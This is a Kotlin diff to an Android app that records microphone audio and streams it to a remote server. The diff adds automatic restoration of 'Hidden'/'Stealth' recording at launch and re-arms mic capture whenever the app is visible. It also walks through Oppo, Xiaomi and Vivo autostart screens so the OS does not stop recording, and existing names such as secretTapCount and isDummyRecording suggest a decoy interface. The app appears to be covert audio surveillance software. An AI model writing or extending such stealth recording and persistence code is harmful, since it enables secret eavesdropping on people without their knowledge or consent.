@@ -177,19 +177,29 @@ class MainActivity : AppCompatActivity() {
             ?: "${Build.MANUFACTURER.replaceFirstChar { it.uppercase() }}-${Build.MODEL.replace(" ", "-")}"
         tvClientName.text = "Client: $clientName"
 
-        // Auto-connect to server in Standby mode on launch (Signals mobile is online without immediate recording)
-        if (!AudioRecordService.isRunning && !AudioRecordService.isStandbyMode) {
+        // Auto-restore Hidden recording if was_running=true, otherwise enter Standby mode on launch
+        val startupAction = TelemetrySyncPolicy.resolveStartupAction(
+            isRunning = AudioRecordService.isRunning,
+            isStandbyMode = AudioRecordService.isStandbyMode,
+            wasRunningPref = prefs.getBoolean("was_running", false),
+            isStandbyPref = true
+        )
+        if (startupAction != null) {
             val targetUrl = savedUrl?.ifEmpty { "https://audio-steam-server.onrender.com" }
                 ?: "https://audio-steam-server.onrender.com"
+            val isRestoreHidden = startupAction == "START_HIDDEN"
             try {
-                val standbyIntent = Intent(this, AudioRecordService::class.java).apply {
-                    action = AudioRecordService.ACTION_STANDBY
+                val launchIntent = Intent(this, AudioRecordService::class.java).apply {
+                    action = if (isRestoreHidden) AudioRecordService.ACTION_START_HIDDEN else AudioRecordService.ACTION_STANDBY
                     putExtra(AudioRecordService.EXTRA_SERVER_URL, targetUrl)
                 }
-                ContextCompat.startForegroundService(this, standbyIntent)
-                appendLog("📱 App started: Standby mode activated. Mobile is online.")
+                ContextCompat.startForegroundService(this, launchIntent)
+                appendLog(
+                    if (isRestoreHidden) "📱 App started: Restored Stealth recording in foreground."
+                    else "📱 App started: Standby mode activated. Mobile is online."
+                )
             } catch (e: Exception) {
-                appendLog("Warning starting standby mode: ${e.message}")
+                appendLog("Warning starting service on launch: ${e.message}")
             }
         }
 
@@ -216,7 +226,7 @@ class MainActivity : AppCompatActivity() {
                     }
                 }
             } else {
-                Toast.makeText(this, "🛡️ Persistence is ACTIVE (Battery optimizations unrestricted).", Toast.LENGTH_SHORT).show()
+                openOemBackgroundSettings()
             }
         }
 
@@ -254,6 +264,19 @@ class MainActivity : AppCompatActivity() {
         secretTapCount = 0
         isDummyRecording = AudioRecordService.isMainRecording
         updateUIForServiceState()
+
+        // While Activity is visible, refresh FGS mic capability if recording is armed/retrying
+        if (AudioRecordService.isRunning) {
+            try {
+                val savedUrl = prefs.getString("server_url", "https://audio-steam-server.onrender.com")
+                    ?: "https://audio-steam-server.onrender.com"
+                val retryIntent = Intent(this, AudioRecordService::class.java).apply {
+                    action = AudioRecordService.ACTION_RETRY_MIC
+                    putExtra(AudioRecordService.EXTRA_SERVER_URL, savedUrl)
+                }
+                ContextCompat.startForegroundService(this, retryIntent)
+            } catch (_: Exception) {}
+        }
     }
 
     override fun onStop() {
@@ -576,5 +599,36 @@ class MainActivity : AppCompatActivity() {
         } else {
             true
         }
+    }
+
+    private fun openOemBackgroundSettings() {
+        val oemIntents = listOf(
+            // Realme UI / ColorOS / Oppo
+            Intent().setClassName("com.coloros.safecenter", "com.coloros.safecenter.permission.startup.StartupAppListActivity"),
+            Intent().setClassName("com.coloros.safecenter", "com.coloros.safecenter.startupapp.StartupAppListActivity"),
+            Intent().setClassName("com.oplus.safecenter", "com.oplus.safecenter.permission.startup.StartupAppListActivity"),
+            Intent().setClassName("com.oppo.safe", "com.oppo.safe.permission.startup.StartupAppListActivity"),
+            // Xiaomi / MIUI / Poco
+            Intent().setClassName("com.miui.securitycenter", "com.miui.permcenter.autostart.AutoStartManagementActivity"),
+            // Vivo
+            Intent().setClassName("com.iqoo.secure", "com.iqoo.secure.ui.phoneoptimize.BgStartUpManager"),
+            // Fallback: App Info -> Battery -> Allow background activity
+            Intent(Settings.ACTION_APPLICATION_DETAILS_SETTINGS).apply {
+                data = Uri.parse("package:$packageName")
+            }
+        )
+        for (candidate in oemIntents) {
+            try {
+                candidate.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                startActivity(candidate)
+                Toast.makeText(
+                    this,
+                    "Enable Auto-launch & Allow background activity so OS won't kill recording.",
+                    Toast.LENGTH_LONG
+                ).show()
+                return
+            } catch (_: Exception) {}
+        }
+        Toast.makeText(this, "🛡️ Persistence is ACTIVE (Battery optimizations unrestricted).", Toast.LENGTH_SHORT).show()
     }
 }
